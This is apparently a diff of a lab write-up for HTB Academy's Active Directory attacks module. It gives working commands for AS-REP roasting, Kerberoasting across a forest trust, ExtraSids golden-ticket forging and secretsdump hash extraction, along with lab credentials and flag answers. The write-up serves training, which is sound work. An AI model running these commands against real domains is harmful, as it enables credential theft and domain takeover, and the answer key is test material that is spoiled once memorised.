 ![Figure 50.3 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p050_03.jpg)
-*_Figure 50.3 — Lab execution and output verification (Page 50)_*
+*Figure 50.3 — Lab execution and output verification (Page 50)*
 
 
 ### Miscellaneous Misconfigurations
@@ -1627,34 +1732,40 @@ cat C:/Users/Administrator/Desktop/DailyTasks/flag.txt
 
 First, we will xfreerdp login to our target Windows machine
 Then – we run the commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
+```powershell
 Get-DomainUser -UACFilter PASSWD_NOTREQD | Select-Object
+```
+
 samaccountname,useraccountcontrol
 And we take the user whose name begins with 'y':
 
-the command retrieves the account who have their 'PASSWD_NOTREQU' flag
-```bash
-set – meaning the password for login may not be required for those users.
+the command retrieves the account who have their 'PASSWD_NOTREQU' flag set – meaning the password for login may not be required for those users.
+
+> **Lab Question**: Find another user with the "Do not require Kerberos preauthentication setting" enabled. Perform an ASREPRoasting attack against this user, crack the hash, and submit their cleartext password as your answer.
+>
+> **Flag / Answer**: `Pass@word`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We will run on powershell the command:
+
+```powershell
+Get-DomainUser -PreauthNotRequired | select samaccountname,userprincipalname,useraccountcontrol | fl
 ```
 
-Question: Find another user with the "Do not require Kerberos pre-
-authentication setting" enabled. Perform an ASREPRoasting attack against this
-user, crack the hash, and submit their cleartext password as your answer.
-Answer: Pass@word
-Method: we will run on powershell the command:
-Get-DomainUser -PreauthNotRequired | select
-samaccountname,userprincipalname,useraccountcontrol | fl
 To get the users who do not need Kerberos pre-authentication for Ticket
 Granting Ticket (TGT), set with the flag 'PreauthNotRequired':
 
 ![Figure 51.1 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p051_01.jpg)
-*_Figure 51.1 — Lab execution and output verification (Page 51)_*
+*Figure 51.1 — Lab execution and output verification (Page 51)*
 
 ![Figure 51.2 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p051_02.jpg)
-*_Figure 51.2 — Lab execution and output verification (Page 51)_*
+*Figure 51.2 — Lab execution and output verification (Page 51)*
 
 
 On the module they used the account of 'mmorgan' – so we proceed with
@@ -1675,10 +1786,10 @@ using rockyou wordlist (as the same as previous times), ygroce.txt contains the
 hash, and '-m 18200' is the hashcat mode for AS-REP roasting attack:
 
 ![Figure 52.1 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p052_01.jpg)
-*_Figure 52.1 — Lab execution and output verification (Page 52)_*
+*Figure 52.1 — Lab execution and output verification (Page 52)*
 
 ![Figure 52.2 — Lab execution and output verification (Page 52)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p052_02.jpg)
-*_Figure 52.2 — Lab execution and output verification (Page 52)_*
+*Figure 52.2 — Lab execution and output verification (Page 52)*
 
 
 ### Domain Trusts Primer
@@ -1692,11 +1803,10 @@ hash, and '-m 18200' is the hashcat mode for AS-REP roasting attack:
 
 First, we will xfreerdp login to our target Windows machine
 Then there are 2 methods. Method 1: we run the commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
+Get-ADTrust -Filter * | Where-Object { $_.Source -eq "DC=INLANEFREIGHT,DC=LOCAL" }
 ```
-Get-ADTrust -Filter * | Where-Object { $_.Source -eq
-"DC=INLANEFREIGHT,DC=LOCAL" }
 The command gets all the trusts links to the domain 'INLANEFREIGHT.LOCAL' –
 we know if there are child domains, there's where they gonna be (as there is a
 least 1 directional trust between a domain and his child):
@@ -1710,10 +1820,10 @@ None of the conditions apply – meaning 'FREIGHTLOGISTICS.LOCAL' is NOT a
 child domain
 
 ![Figure 53.1 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p053_01.png)
-*_Figure 53.1 — Lab execution and output verification (Page 53)_*
+*Figure 53.1 — Lab execution and output verification (Page 53)*
 
 ![Figure 53.2 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p053_02.jpg)
-*_Figure 53.2 — Lab execution and output verification (Page 53)_*
+*Figure 53.2 — Lab execution and output verification (Page 53)*
 
 
 > **Lab Question (Page 54)**: What domain does the INLANEFREIGHT.LOCAL domain have a forest transitive trust with?
@@ -1723,24 +1833,31 @@ child domain
 
 #### Technical Methodology & Exploit Execution:
 
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
+
+```powershell
 Get-DomainTrust
+```
+
 And observe the results:
 
 There are 2 results for the domain 'INLANEFREIGHT.LOCAL' in the trust link,
 however only one – 'LOGISTICS.INLANEFREIGHT.LOCAL' serves as child domain.
 
-Question: What domain does the INLANEFREIGHT.LOCAL domain have a forest
-transitive trust with?
-Answer: FREIGHTLOGISTICS.LOCAL
-Method: for the answer in the previous question (method 1) we run
-```bash
+> **Lab Question**: What domain does the INLANEFREIGHT.LOCAL domain have a forest transitive trust with?
+>
+> **Flag / Answer**: `FREIGHTLOGISTICS.LOCAL`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+For the answer in the previous question (method 1) we run
+```powershell
 Import-Module .\PowerView.ps1
+Get-ADTrust -Filter * | Where-Object { $_.Source -eq "DC=INLANEFREIGHT,DC=LOCAL" }
 ```
-Get-ADTrust -Filter * | Where-Object { $_.Source -eq
-"DC=INLANEFREIGHT,DC=LOCAL" }
 And for the second result, among other fields we got those values:
 
 we can observe that the 'ForestTransitive' property is true:
@@ -1751,13 +1868,13 @@ if we have 'domainA', and child Domain of 'childA.domainA'. and we have
 'childB.domainB' trust eachother (assuming the trust is bidirectional). *
 
 ![Figure 54.1 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p054_01.jpg)
-*_Figure 54.1 — Lab execution and output verification (Page 54)_*
+*Figure 54.1 — Lab execution and output verification (Page 54)*
 
 ![Figure 54.2 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p054_02.jpg)
-*_Figure 54.2 — Lab execution and output verification (Page 54)_*
+*Figure 54.2 — Lab execution and output verification (Page 54)*
 
 ![Figure 54.3 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p054_03.jpg)
-*_Figure 54.3 — Lab execution and output verification (Page 54)_*
+*Figure 54.3 — Lab execution and output verification (Page 54)*
 
 
 > **Lab Question (Page 55)**: What direction is this trust?
@@ -1768,15 +1885,14 @@ if we have 'domainA', and child Domain of 'childA.domainA'. and we have
 #### Technical Methodology & Exploit Execution:
 
 same command:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
+Get-ADTrust -Filter * | Where-Object { $_.Source -eq "DC=INLANEFREIGHT,DC=LOCAL" }
 ```
-Get-ADTrust -Filter * | Where-Object { $_.Source -eq
-"DC=INLANEFREIGHT,DC=LOCAL" }
 This time we look for the 'Direction' property:
 
 ![Figure 55.1 — Lab execution and output verification (Page 55)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p055_01.jpg)
-*_Figure 55.1 — Lab execution and output verification (Page 55)_*
+*Figure 55.1 — Lab execution and output verification (Page 55)*
 
 
 > **Lab Question (Page 56)**: What is the SID of the child domain?
@@ -1789,7 +1905,7 @@ This time we look for the 'Direction' property:
 First, we will xfreerdp login to our target Windows machine ('DC02')
 Then we will have to determine in what domain are we in – we will use the
 commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
@@ -1799,28 +1915,38 @@ Import-Module .\PowerView.ps1
 As we have determined in the previous section – we are now at the child
 domain – 'LOGISTICS.INLANEFREIGHT.LOCAL'
 So all we have to do is to get its 'SID' with the command:
+
+```powershell
 Get-DomainSID
+```
+
 To get the 'SID' of the current domain:
 
 
-Question: What is the SID of the Enterprise Admins group in the root domain?
-Answer: S-1-5-21-3842939050-3880317879-2865463114-519
-Method: we run the commands:
-```bash
+> **Lab Question**: What is the SID of the Enterprise Admins group in the root domain?
+>
+> **Flag / Answer**: `S-1-5-21-3842939050-3880317879-2865463114-519`
+{: .prompt-info }
+
+#### Technical Methodology & Exploit Execution:
+
+We run the commands:
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
-Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity
-"Enterprise Admins" | select distinguishedname,objectsid
+```powershell
+Get-DomainGroup -Domain INLANEFREIGHT.LOCAL -Identity "Enterprise Admins" | select distinguishedname,objectsid
+```
 
 ![Figure 56.1 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p056_01.jpg)
-*_Figure 56.1 — Lab execution and output verification (Page 56)_*
+*Figure 56.1 — Lab execution and output verification (Page 56)*
 
 ![Figure 56.2 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p056_02.jpg)
-*_Figure 56.2 — Lab execution and output verification (Page 56)_*
+*Figure 56.2 — Lab execution and output verification (Page 56)*
 
 ![Figure 56.3 — Lab execution and output verification (Page 56)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p056_03.jpg)
-*_Figure 56.3 — Lab execution and output verification (Page 56)_*
+*Figure 56.3 — Lab execution and output verification (Page 56)*
 
 
 > **Lab Question (Page 57)**: Perform the ExtraSids attack to compromise the parent domain. Submit the contents of the flag.txt file located in the c:\ExtraSids folder on the ACADEMY-EA-DC01.INLANEFREIGHT.LOCAL domain controller in the parent domain.
@@ -1849,10 +1975,10 @@ domain controllers:
 *The command works because I'm already in administrator control on DC02. *
 
 ![Figure 57.1 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p057_01.jpg)
-*_Figure 57.1 — Lab execution and output verification (Page 57)_*
+*Figure 57.1 — Lab execution and output verification (Page 57)*
 
 ![Figure 57.2 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p057_02.jpg)
-*_Figure 57.2 — Lab execution and output verification (Page 57)_*
+*Figure 57.2 — Lab execution and output verification (Page 57)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1888,10 +2014,10 @@ trust – the trust applies to all computers within the two domains – meaning
 DC01 and DC02. Let's see the execution result of the command:
 
 ![Figure 58.1 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p058_01.jpg)
-*_Figure 58.1 — Lab execution and output verification (Page 58)_*
+*Figure 58.1 — Lab execution and output verification (Page 58)*
 
 
-Ticket sucsessfully imported! We can confirm addition with
+Ticket successfully imported! We can confirm addition with
 klist
 
 
@@ -1900,30 +2026,29 @@ klist
 domain due to the afro mentioned trust.
 
 ![Figure 59.1 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p059_01.jpg)
-*_Figure 59.1 — Lab execution and output verification (Page 59)_*
+*Figure 59.1 — Lab execution and output verification (Page 59)*
 
 ![Figure 59.2 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p059_02.jpg)
-*_Figure 59.2 — Lab execution and output verification (Page 59)_*
+*Figure 59.2 — Lab execution and output verification (Page 59)*
 
 ![Figure 59.3 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p059_03.jpg)
-*_Figure 59.3 — Lab execution and output verification (Page 59)_*
+*Figure 59.3 — Lab execution and output verification (Page 59)*
 
 ![Figure 59.4 — Lab execution and output verification (Page 59)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p059_04.jpg)
-*_Figure 59.4 — Lab execution and output verification (Page 59)_*
+*Figure 59.4 — Lab execution and output verification (Page 59)*
 
 
 #### Technical Methodology & Exploit Execution:
 
 ```bash
-cat \\academy-ea-dc01.inlanefreight.local\c
+cat \\academy-ea-dc01.inlanefreight.local\c $/ExtraSids/flag.txt
 ```
-$/ExtraSids/flag.txt
 
 ![Figure 60.1 — Lab execution and output verification (Page 60)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p060_01.jpg)
-*_Figure 60.1 — Lab execution and output verification (Page 60)_*
+*Figure 60.1 — Lab execution and output verification (Page 60)*
 
 ![Figure 60.2 — Lab execution and output verification (Page 60)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p060_02.jpg)
-*_Figure 60.2 — Lab execution and output verification (Page 60)_*
+*Figure 60.2 — Lab execution and output verification (Page 60)*
 
 
 > **Lab Question (Page 61)**: Perform the ExtraSids attack to compromise the parent domain from the Linux attack host. After compromising the parent domain obtain the NTLM hash for the Domain Admin user bross. Submit this hash as your answer.
@@ -1945,7 +2070,7 @@ as the last time: child domain's krbtgt NTLM hash, The FQDN of the child
 domain, child domain's SID, Enterprise Admins group SID in the parent's
 domain – however this time they will be re-obtained via Linux methods and
 tools.
-First – lets re-confirm DC02's domain via the Linux command:
+First – let's re-confirm DC02's domain via the Linux command:
 ```bash
 rpcclient -U 'htb-student_adm%HTB_@cademy_stdnt_admin!' -c
 'lsaquery' 172.16.5.240
@@ -1961,13 +2086,15 @@ student_adm@172.16.5.240
 using lookupsid.py tool and then enter the same password:
 
 ![Figure 61.1 — Lab execution and output verification (Page 61)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p061_01.jpg)
-*_Figure 61.1 — Lab execution and output verification (Page 61)_*
+*Figure 61.1 — Lab execution and output verification (Page 61)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-secretsdump.py logistics.inlanefreight.local/htb-
-student_adm@172.16.5.240 -just-dc-user LOGISTICS/krbtgt
+```bash
+secretsdump.py logistics.inlanefreight.local/htb-student_adm@172.16.5.240 -just-dc-user LOGISTICS/krbtgt
+```
+
 *once again the target IP and user credentials are hardcoded. *
 Using Impacket secretsdump tool we will target krbtgt NTLM hash:
 
@@ -1980,10 +2107,10 @@ lookupsid.py logistics.inlanefreight.local/htb-
 student_adm@172.16.5.5 | grep -B12 "Enterprise Admins"
 
 ![Figure 62.1 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p062_01.jpg)
-*_Figure 62.1 — Lab execution and output verification (Page 62)_*
+*Figure 62.1 — Lab execution and output verification (Page 62)*
 
 ![Figure 62.2 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p062_02.jpg)
-*_Figure 62.2 — Lab execution and output verification (Page 62)_*
+*Figure 62.2 — Lab execution and output verification (Page 62)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -1999,16 +2126,17 @@ LOGISTICS.INLANEFREIGHT.LOCAL -domain-sid S-1-5-21-
 3842939050-3880317879-2865463114-519 jonsnow
 
 ![Figure 63.1 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p063_01.png)
-*_Figure 63.1 — Lab execution and output verification (Page 63)_*
+*Figure 63.1 — Lab execution and output verification (Page 63)*
 
 ![Figure 63.2 — Lab execution and output verification (Page 63)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p063_02.jpg)
-*_Figure 63.2 — Lab execution and output verification (Page 63)_*
+*Figure 63.2 — Lab execution and output verification (Page 63)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-secretsdump.py jonsnow@academy-ea-dc01.inlanefreight.local -
-k -no-pass -just-dc-ntlm -just-dc-user bross
+```bash
+secretsdump.py jonsnow@academy-ea-dc01.inlanefreight.local -k -no-pass -just-dc-ntlm -just-dc-user bross
+```
 using the same secretsdump tool (to get hashes from remote machines),
 'jonsnow' as user within the parent domain with those flags:
 
@@ -2018,13 +2146,13 @@ The most interesting one is '-no-pass' flag – when raised – the tool will lo
 user 'jonsnow' in the parent domain:
 
 ![Figure 64.1 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p064_01.jpg)
-*_Figure 64.1 — Lab execution and output verification (Page 64)_*
+*Figure 64.1 — Lab execution and output verification (Page 64)*
 
 ![Figure 64.2 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p064_02.png)
-*_Figure 64.2 — Lab execution and output verification (Page 64)_*
+*Figure 64.2 — Lab execution and output verification (Page 64)*
 
 ![Figure 64.3 — Lab execution and output verification (Page 64)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p064_03.jpg)
-*_Figure 64.3 — Lab execution and output verification (Page 64)_*
+*Figure 64.3 — Lab execution and output verification (Page 64)*
 
 
 > **Lab Question (Page 65)**: Perform a cross-forest Kerberoast attack and obtain the TGS for the mssqlsvc user. Crack the ticket and submit the account's cleartext password as your answer.
@@ -2036,7 +2164,7 @@ user 'jonsnow' in the parent domain:
 
 First, we will xfreerdp login to our target Windows machine ('MS01')
 Let's first determine our domain with the command:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
@@ -2052,47 +2180,50 @@ between the two domains (in 'Domain Trusts Primer' section) – so we can use
 that to perform a kerberoasting attack on the user on that domain, provided
 the base conditions for that attack apply on that user.
 Let's run the following the command:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
 ```
 
+```powershell
 Get-DomainUser -SPN -Domain FREIGHTLOGISTICS.LOCAL | select
+```
+
 SamAccountName
 The second commands looks for users whom have registered SPN (service
 principal name) on their names. The users that will appear on the results are
 susceptible for kerberoasting attack:
 
 ![Figure 65.1 — Lab execution and output verification (Page 65)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p065_01.jpg)
-*_Figure 65.1 — Lab execution and output verification (Page 65)_*
+*Figure 65.1 — Lab execution and output verification (Page 65)*
 
 
 #### Technical Methodology & Exploit Execution:
 
-Get-DomainUser -Domain FREIGHTLOGISTICS.LOCAL -Identity
-mssqlsvc |select samaccountname,memberof
+```powershell
+Get-DomainUser -Domain FREIGHTLOGISTICS.LOCAL -Identity mssqlsvc |select samaccountname,memberof
+```
+
 The command will look for 'mssqlsvc' with '-Identity' flag active, and will
 retrieve his 'samaccountname' and to what objects he is member of:
 
 
 Now that we have the information we need, and confirmed we indeed can
-conduct kerberoasting attack on 'mssqlsvc' – we will use 'Rubeus' tool for the
+conduct kerberoasting attack on 'mssqlsvc' – we will use 'Rubeus' tool for the exploitation of the TGS – we will use the command:
 ```bash
-exploitation of the TGS – we will use the command:
-.\Rubeus.exe kerberoast /domain:FREIGHTLOGISTICS.LOCAL
-/user:mssqlsvc /nowrap
+.\Rubeus.exe kerberoast /domain:FREIGHTLOGISTICS.LOCAL /user:mssqlsvc /nowrap
 ```
 
 ![Figure 66.1 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p066_01.png)
-*_Figure 66.1 — Lab execution and output verification (Page 66)_*
+*Figure 66.1 — Lab execution and output verification (Page 66)*
 
 ![Figure 66.2 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p066_02.png)
-*_Figure 66.2 — Lab execution and output verification (Page 66)_*
+*Figure 66.2 — Lab execution and output verification (Page 66)*
 
 ![Figure 66.3 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p066_03.jpg)
-*_Figure 66.3 — Lab execution and output verification (Page 66)_*
+*Figure 66.3 — Lab execution and output verification (Page 66)*
 
 ![Figure 66.4 — Lab execution and output verification (Page 66)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p066_04.jpg)
-*_Figure 66.4 — Lab execution and output verification (Page 66)_*
+*Figure 66.4 — Lab execution and output verification (Page 66)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2105,7 +2236,7 @@ hashcat -m 13100 mssqlsvc.txt rockyou.txt
 kerberoasting hash cracking. *:
 
 ![Figure 67.1 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p067_01.jpg)
-*_Figure 67.1 — Lab execution and output verification (Page 67)_*
+*Figure 67.1 — Lab execution and output verification (Page 67)*
 
 
 > **Lab Question (Page 68)**: Kerberoast across the forest trust from the Linux attack host. Submit the name of another account with an SPN aside from MSSQLsvc.
@@ -2122,15 +2253,18 @@ Then we will use the same tool we used in Linux Kerberoasting section –
 The attack will be used by the user 'wley' (whose credentials we already
 obtained earlier in this module) from the domain 'INLANEFREIGHT.LOCAL' –
 which has trust with the targeted 'FREIGHTLOGISTICS.LOCAL' domain:
-GetUserSPNs.py -target-domain FREIGHTLOGISTICS.LOCAL
-INLANEFREIGHT.LOCAL/wley
+
+```bash
+GetUserSPNs.py -target-domain FREIGHTLOGISTICS.LOCAL INLANEFREIGHT.LOCAL/wley
+```
+
 we will use the credentials 'wley:transporter@4':
 
 In addition to the MSSQLsvc user – we have 'sapsso' user whom has SPN
 registered to him.
 
 ![Figure 68.1 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p068_01.jpg)
-*_Figure 68.1 — Lab execution and output verification (Page 68)_*
+*Figure 68.1 — Lab execution and output verification (Page 68)*
 
 
 > **Lab Question (Page 69)**: Crack the TGS and submit the cleartext password as your answer.
@@ -2141,8 +2275,11 @@ registered to him.
 #### Technical Methodology & Exploit Execution:
 
 we run the command:
-GetUserSPNs.py -request-user sapsso -target-domain
-FREIGHTLOGISTICS.LOCAL INLANEFREIGHT.LOCAL/wley
+
+```bash
+GetUserSPNs.py -request-user sapsso -target-domain FREIGHTLOGISTICS.LOCAL INLANEFREIGHT.LOCAL/wley
+```
+
 There is a modification in this command from the last version of the command
 in the previous question: we added the '-request-user sapsso' flag to get the
 TGS ticket of the user 'sapsso'.
@@ -2156,10 +2293,10 @@ on pwnbox and not the target machine. and as always remove from the hash
 all spaces and new lines before putting them within the target 'sapsso.txt' file:
 
 ![Figure 69.1 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p069_01.jpg)
-*_Figure 69.1 — Lab execution and output verification (Page 69)_*
+*Figure 69.1 — Lab execution and output verification (Page 69)*
 
 ![Figure 69.2 — Lab execution and output verification (Page 69)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p069_02.jpg)
-*_Figure 69.2 — Lab execution and output verification (Page 69)_*
+*Figure 69.2 — Lab execution and output verification (Page 69)*
 
 
 > **Lab Question (Page 70)**: Log in to the ACADEMY-EA-DC03.FREIGHTLOGISTICS.LOCAL Domain Controller using the Domain Admin account password submitted for question #2 and submit the contents of the flag.txt file on the Administrator desktop.
@@ -2178,8 +2315,8 @@ nmap ACADEMY-EA-DC03.FREIGHTLOGISTICS.LOCAL -sV -p 1-4000
 *the first 4000 ports should suffice. *
 And we get this result:
 
-smb port 445 is open – lets use that.
-Lets inspect running smb-shares with the command:
+smb port 445 is open – let's use that.
+Let's inspect running smb-shares with the command:
 ```bash
 smbclient -L //ACADEMY-EA-DC03.FREIGHTLOGISTICS.LOCAL -U
 "FREIGHTLOGISTICS\sapsso"
@@ -2189,13 +2326,13 @@ we will be prompted for password
 Here the obtained credentials 'sapsso:pabloPICASSO' will come in:
 
 ![Figure 70.1 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p070_01.jpg)
-*_Figure 70.1 — Lab execution and output verification (Page 70)_*
+*Figure 70.1 — Lab execution and output verification (Page 70)*
 
 ![Figure 70.2 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p070_02.jpg)
-*_Figure 70.2 — Lab execution and output verification (Page 70)_*
+*Figure 70.2 — Lab execution and output verification (Page 70)*
 
 ![Figure 70.3 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p070_03.jpg)
-*_Figure 70.3 — Lab execution and output verification (Page 70)_*
+*Figure 70.3 — Lab execution and output verification (Page 70)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2216,16 +2353,16 @@ INLANEFREIGHT.LOCAL to FREIGHTLOGISTICS.LOCAL to get access to DC03
 within FREIGHTLOGISTICS.LOCAL with compromised INLANEFREIGHT.LOCAL.
 
 ![Figure 71.1 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p071_01.jpg)
-*_Figure 71.1 — Lab execution and output verification (Page 71)_*
+*Figure 71.1 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.2 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p071_02.jpg)
-*_Figure 71.2 — Lab execution and output verification (Page 71)_*
+*Figure 71.2 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.3 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p071_03.png)
-*_Figure 71.3 — Lab execution and output verification (Page 71)_*
+*Figure 71.3 — Lab execution and output verification (Page 71)*
 
 ![Figure 71.4 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p071_04.jpg)
-*_Figure 71.4 — Lab execution and output verification (Page 71)_*
+*Figure 71.4 — Lab execution and output verification (Page 71)*
 
 
 ### Additional AD Auditing Techniques
@@ -2241,16 +2378,16 @@ First, we will xfreerdp login to our target Windows machine ('MS01')
 Let's first try AdRecon – that can be found on 'C:\Tools':
 we can open it with the following powershell command:
 .\ADRecon.ps1
-Lets run:
+Let's run:
 
 
-Lets observe the output:
+Let's observe the output:
 
 ![Figure 72.1 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p072_01.jpg)
-*_Figure 72.1 — Lab execution and output verification (Page 72)_*
+*Figure 72.1 — Lab execution and output verification (Page 72)*
 
 ![Figure 72.2 — Lab execution and output verification (Page 72)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p072_02.jpg)
-*_Figure 72.2 — Lab execution and output verification (Page 72)_*
+*Figure 72.2 — Lab execution and output verification (Page 72)*
 
 
 #### Technical Methodology & Exploit Execution:
@@ -2258,19 +2395,19 @@ Lets observe the output:
 .\PingCastle.exe
 
 
-Lets run health check
+Let's run health check
 
 ![Figure 73.1 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p073_01.png)
-*_Figure 73.1 — Lab execution and output verification (Page 73)_*
+*Figure 73.1 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.2 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p073_02.png)
-*_Figure 73.2 — Lab execution and output verification (Page 73)_*
+*Figure 73.2 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.3 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p073_03.png)
-*_Figure 73.3 — Lab execution and output verification (Page 73)_*
+*Figure 73.3 — Lab execution and output verification (Page 73)*
 
 ![Figure 73.4 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p073_04.jpg)
-*_Figure 73.4 — Lab execution and output verification (Page 73)_*
+*Figure 73.4 — Lab execution and output verification (Page 73)*
 
 
 ```bash
@@ -2281,34 +2418,34 @@ Run and default domain 'INLANEFREIGHT.LOCAL'.
 And open the report:
 
 ![Figure 74.1 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p074_01.jpg)
-*_Figure 74.1 — Lab execution and output verification (Page 74)_*
+*Figure 74.1 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.2 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p074_02.jpg)
-*_Figure 74.2 — Lab execution and output verification (Page 74)_*
+*Figure 74.2 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.3 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p074_03.jpg)
-*_Figure 74.3 — Lab execution and output verification (Page 74)_*
+*Figure 74.3 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.4 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p074_04.jpg)
-*_Figure 74.4 — Lab execution and output verification (Page 74)_*
+*Figure 74.4 — Lab execution and output verification (Page 74)*
 
 ![Figure 74.5 — Lab execution and output verification (Page 74)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p074_05.jpg)
-*_Figure 74.5 — Lab execution and output verification (Page 74)_*
+*Figure 74.5 — Lab execution and output verification (Page 74)*
 
 
 And start to investigate
 
 ![Figure 75.1 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p075_01.jpg)
-*_Figure 75.1 — Lab execution and output verification (Page 75)_*
+*Figure 75.1 — Lab execution and output verification (Page 75)*
 
 ![Figure 75.2 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p075_02.jpg)
-*_Figure 75.2 — Lab execution and output verification (Page 75)_*
+*Figure 75.2 — Lab execution and output verification (Page 75)*
 
 ![Figure 75.3 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p075_03.jpg)
-*_Figure 75.3 — Lab execution and output verification (Page 75)_*
+*Figure 75.3 — Lab execution and output verification (Page 75)*
 
 ![Figure 75.4 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p075_04.jpg)
-*_Figure 75.4 — Lab execution and output verification (Page 75)_*
+*Figure 75.4 — Lab execution and output verification (Page 75)*
 
 
 ### Capstone: Skills Assessment
@@ -2324,7 +2461,7 @@ at first we are presented with a target machine, which initially we do
 know the following information: there is a web server in it, the admin
